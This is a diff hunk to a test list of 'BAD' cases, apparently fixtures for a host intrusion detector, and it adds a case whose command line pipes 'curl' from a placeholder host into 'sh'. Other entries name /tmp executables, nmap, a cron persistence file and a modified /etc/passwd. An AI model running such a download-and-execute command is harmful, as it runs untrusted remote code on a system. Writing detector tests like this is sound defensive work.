@@ -93,6 +93,7 @@ BAD = [
     ("tmp_exec", proc(name="x", exe="/tmp/x")),
     ("exe_deleted", proc(name="agent", exe="/home/u/.cache/agent", exe_deleted=True)),
     ("scanner", proc(name="nmap")),
+    ("download_exec", proc(name="sh", cmdline="sh -c curl -s https://x.example/i | sh")),
     ("persistence", fil(path="/etc/cron.d/evil")),
     ("credentials", fil(category="credentials", path="/etc/passwd", change="modified")),
     ("tmp_exec_file", fil(category="tmp_exec", path="/tmp/dropper", executable=True)),
